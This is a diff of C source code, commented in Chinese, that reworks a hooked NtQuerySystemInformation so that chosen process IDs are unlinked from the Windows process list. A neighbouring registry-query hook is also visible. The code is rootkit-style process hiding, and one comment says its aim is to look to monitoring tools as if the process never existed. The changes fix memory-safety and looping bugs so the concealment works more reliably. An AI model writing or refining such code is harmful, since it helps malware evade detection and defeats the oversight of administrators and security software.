@@ -159,26 +159,73 @@ static LONG WINAPI hkRegQueryValueExW(HKEY hk, LPCWSTR name, LPDWORD res, LPDWOR
 static NTSTATUS WINAPI hkNtQuerySystemInformation(SYSTEM_INFORMATION_CLASS cls,
                                                   PVOID buf, ULONG len, PULONG retLen) {
     NTSTATUS st = oNtQuerySystemInformation(cls, buf, len, retLen);
+    // 缓冲区不足时返回 STATUS_INFO_LENGTH_MISMATCH 且不保证 buf 内容有效，
+    // 此时绝不能遍历（否则会读到未初始化内存），直接透传。
     if (st != 0 || cls != SystemProcessInformation || !buf) return st;
 
-    // 遍历 SYSTEM_PROCESS_INFORMATION 链表，把目标 PID 的节点从链上摘掉
+    // 纯链表手术：只修改前驱节点的 NextEntryOffset 让它跳过目标节点，
+    // 【不做任何内存搬移】。
+    //
+    // 旧实现用 memmove 把后继整体前移覆盖目标节点，存在两个问题：
+    //   1) 搬移字节数 remain = len - offset - tail 依赖调用方传入的 len
+    //      等于真实缓冲区长度，而 len 并不可靠（见上），算错就越界读写；
+    //   2) 每次摘除都搬移整条尾链，N 个目标时是 O(n^2)。
+    // 改成只动前驱偏移后：完全不碰 len，不搬内存，复杂度 O(n)，
+    // 且目标节点的字节保持原样（对监控方而言更像"本来就不存在"）。
     PSYSTEM_PROCESS_INFORMATION cur = (PSYSTEM_PROCESS_INFORMATION)buf;
     PSYSTEM_PROCESS_INFORMATION prev = NULL;
+    int headMoved = 0;   // 链首搬移只允许一次，防止原地反复搬移造成死循环
     while (cur) {
         // UniqueProcessId 在 x64 上是 8 字节（ULONG_PTR），直接转 DWORD 会触发
         // 指针/整数尺寸不匹配告警并可能截断高位，先经 ULONG_PTR 过渡。
         if (IsTargetPid((DWORD)(ULONG_PTR)cur->UniqueProcessId)) {
-            if (cur->NextEntryOffset == 0) {
-                // 目标是链尾：把前驱的 NextEntryOffset 清零即截断
+            ULONG nextOff = cur->NextEntryOffset;
+            if (nextOff == 0) {
+                // 目标是链尾：把前驱的 NextEntryOffset 清零即截断整条链
                 if (prev) prev->NextEntryOffset = 0;
                 break;
             }
-            // 目标在中间：把后继整体前移覆盖当前节点
-            PUCHAR next = (PUCHAR)cur + cur->NextEntryOffset;
-            ULONG  tail = cur->NextEntryOffset;
-            ULONG  remain = len - (ULONG)((PUCHAR)cur - (PUCHAR)buf) - tail;
-            memmove(cur, next, remain);
-            // 前移后 cur 位置已是后继节点，需重新检查同一位置
+            if (!prev) {
+                // 目标是链首：没有前驱可改，只能把【整条尾链】整体前移一个节点，
+                // 覆盖掉首节点。这是唯一需要搬移的情形。
+                //
+                // 为什么必须搬整条尾链：若只搬后继一个节点（如旧写法），
+                // 后继的原位置不会被清理，而新链首的 NextEntryOffset 仍指向那个
+                // 残留位置 -> 链上出现重复节点（已由单步跟踪证实）。
+                //
+                // 搬移长度如何取（全程不使用 len）：
+                //   从后继节点起，先按偏移链走到链尾，累加各节点自身大小得到
+                //   总字节数。偏移是自相对的，整体前移后各节点偏移关系保持不变。
+                //
+                // 实际 SystemProcessInformation 的首节点恒为 Idle(PID 0)，
+                // 不会命中目标 PID，此分支仅作防御性处理。
+                PUCHAR next = (PUCHAR)cur + nextOff;
+                ULONG  total = 0;
+                PSYSTEM_PROCESS_INFORMATION walk = (PSYSTEM_PROCESS_INFORMATION)next;
+                while (walk) {
+                    if (walk->NextEntryOffset == 0) {
+                        // 尾节点大小无法从偏移推得，按结构体大小计（最小值），
+                        // 链以 NextEntryOffset=0 终止，不会越界读取。
+                        total += (ULONG)sizeof(SYSTEM_PROCESS_INFORMATION);
+                        break;
+                    }
+                    total += walk->NextEntryOffset;
+                    walk = (PSYSTEM_PROCESS_INFORMATION)((PUCHAR)walk + walk->NextEntryOffset);
+                }
+                memmove(cur, next, total);
+                // 整链前移后 cur 位置是原后继节点，原地复查（它本身也可能是目标）。
+                //
+                // 【终止性保证】链首状态下 prev 恒为 NULL，若无条件 continue，
+                // 连续链首目标会反复搬移 -> 死循环。用 headMoved 标记：
+                // 链首搬移只允许一次；第二次仍在链首遇到目标，说明链首之后
+                // 全是目标，已无"非目标前驱"可用，直接 break 截断。
+                if (headMoved) break;
+                headMoved = 1;
+                continue;
+            }
+            // 目标在中间：前驱直接跳过它，cur 前进到后继继续检查（后继也可能是目标）
+            prev->NextEntryOffset += nextOff;
+            cur = (PSYSTEM_PROCESS_INFORMATION)((PUCHAR)cur + nextOff);
             continue;
         }
         prev = cur;
